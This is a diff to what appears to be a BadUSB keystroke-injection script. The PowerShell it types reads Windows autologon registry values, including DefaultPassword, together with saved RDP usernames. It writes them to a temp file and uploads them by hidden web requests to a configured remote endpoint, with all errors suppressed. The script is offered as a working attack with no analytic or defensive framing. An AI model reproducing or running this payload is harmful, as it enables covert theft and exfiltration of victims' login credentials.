@@ -15,13 +15,12 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\rd.txt';Get-Child
-STRING Item
-STRING  'HKCU:\Software\Microsoft\Terminal Server Client\Default' -EA 0|%{Get-ItemProperty
-STRING  $_.PSPath}|Select *|Out-File $o -Encoding utf8;Get-ItemProperty
-STRING  'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon'|Select
-STRING  DefaultUserName,AutoAdminLogon,DefaultDomainName|Out-File $o -Append -Encoding utf8;UD $o
-STRING  'rdp-autologon'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\rd.txt';$w=Get-It
+STRING emProperty
+STRING  'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' -EA
+STRING  0;@('DefaultUserName','DefaultDomainName','AutoAdminLogon','DefaultPassword')|Select-Object
+STRING  @{n='k';e={$_}},@{n='v';e={$w.$_}}|Format-List|Out-String|Out-File $o -Encoding
+STRING  utf8;Get-ChildItem 'HKCU:\Software\Microsoft\Terminal Server Client\Default' -EA
+STRING  0|Get-ItemProperty|Format-List PSChildName,UsernameHint|Out-String|Out-File $o -Append
+STRING  -Encoding utf8;UD $o 'rdp-autologon'"
 ENTER
-DELAY 2500
-ALT y
